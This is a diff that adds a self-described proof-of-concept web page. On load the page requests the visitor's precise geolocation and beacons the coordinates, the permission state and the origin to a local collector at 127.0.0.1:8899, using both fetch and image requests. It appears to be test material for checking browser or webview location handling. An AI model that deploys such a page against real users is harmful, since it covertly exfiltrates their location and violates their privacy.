@@ -1,0 +1,59 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>KS01 geo</title>
+<style>
+body{font:16px system-ui,sans-serif;background:#0b0d12;color:#e6e8ee;padding:12px;margin:0}
+h2{font-size:18px;margin:6px 0 10px}
+#L{font:13px/1.35 monospace;white-space:pre-wrap;background:#11151c;padding:10px;border-radius:8px;min-height:120px}
+#S{font:16px/1.4 monospace;white-space:pre-wrap;background:#0b2a14;color:#9ef0b0;padding:10px;border-radius:8px;min-height:70px}
+button{font-size:20px;padding:12px 22px;margin:12px 0;border-radius:10px;border:0;background:#2f6fed;color:#fff}
+</style>
+</head>
+<body>
+<h2>KS01 own PoC page</h2>
+<div id="L">init...</div>
+<pre id="S">waiting for geolocation...</pre>
+<button id="B">GET GEO</button>
+<script>
+var L=document.getElementById('L'), S=document.getElementById('S');
+function log(m){ L.textContent += "\n" + m; try{ console.log(m); }catch(e){} }
+log("href=" + location.href);
+log("origin=" + location.origin + " secure=" + isSecureContext);
+function sink(q){
+  try{ fetch('http://127.0.0.1:8899/hit?' + q).catch(function(e){ log('sink fetch err ' + e); }); }catch(e){ log('sink fetch throw ' + e); }
+  try{ var im = new Image(); im.src = 'http://127.0.0.1:8899/img?' + q + '&_=' + Date.now(); }catch(e){ log('sink img throw ' + e); }
+}
+sink('stage=loaded&origin=' + encodeURIComponent(location.origin));
+function fmt(p){
+  return 'lat=' + p.coords.latitude.toFixed(6) + '&lon=' + p.coords.longitude.toFixed(6) + '&acc=' + Math.round(p.coords.accuracy) + '&src=' + (p.coords.source || '');
+}
+function geo(){
+  log('getCurrentPosition called');
+  sink('stage=geo_call');
+  navigator.geolocation.getCurrentPosition(function(p){
+    var t = fmt(p);
+    var disp = 'GEO OK\nlat=' + p.coords.latitude.toFixed(6) + '\nlon=' + p.coords.longitude.toFixed(6) + '\nacc=' + Math.round(p.coords.accuracy) + 'm\nts=' + new Date(p.timestamp).toISOString();
+    log('GEO OK ' + t);
+    S.textContent = disp;
+    sink('stage=geo_ok&' + t);
+  }, function(e){
+    log('GEO ERR code=' + e.code + ' msg=' + e.message);
+    S.textContent = 'GEO ERR code=' + e.code + ' ' + e.message;
+    sink('stage=geo_err&code=' + e.code + '&msg=' + encodeURIComponent(e.message));
+  }, {enableHighAccuracy:true, timeout:20000, maximumAge:0});
+}
+document.getElementById('B').onclick = geo;
+if (navigator.permissions && navigator.permissions.query) {
+  navigator.permissions.query({name:'geolocation'}).then(function(st){
+    log('perm=' + st.state);
+    sink('stage=perm&state=' + st.state);
+    st.onchange = function(){ log('perm->' + st.state); sink('stage=perm_change&state=' + st.state); };
+  }).catch(function(e){ log('perm err ' + e); });
+}
+setTimeout(geo, 1500);
+</script>
+</body>
+</html>
